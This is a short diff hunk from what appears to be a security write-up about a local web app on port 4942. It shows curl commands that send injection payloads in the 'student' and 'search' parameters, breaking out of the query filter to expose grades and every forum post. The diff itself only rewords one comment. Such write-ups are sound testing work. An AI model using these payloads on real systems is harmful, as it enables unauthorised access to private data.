@@ -461,7 +461,7 @@ curl -s -b "session=<any valid session>" --get \
   "http://localhost:4942/api/grades" --data-urlencode 'student=x" || "1"="1'
 
 # forum search returns every post when the filter is broken out of
-curl -s --get "http://localhost:4942/forum" --data-urlencode 'search=zzz" || "1"="1'   # 13/13 posts
+curl -s --get "http://localhost:4942/forum" --data-urlencode 'search=zzz" || "1"="1'   # every post
 ```
 
 `/api/docs-internal` names the sink:
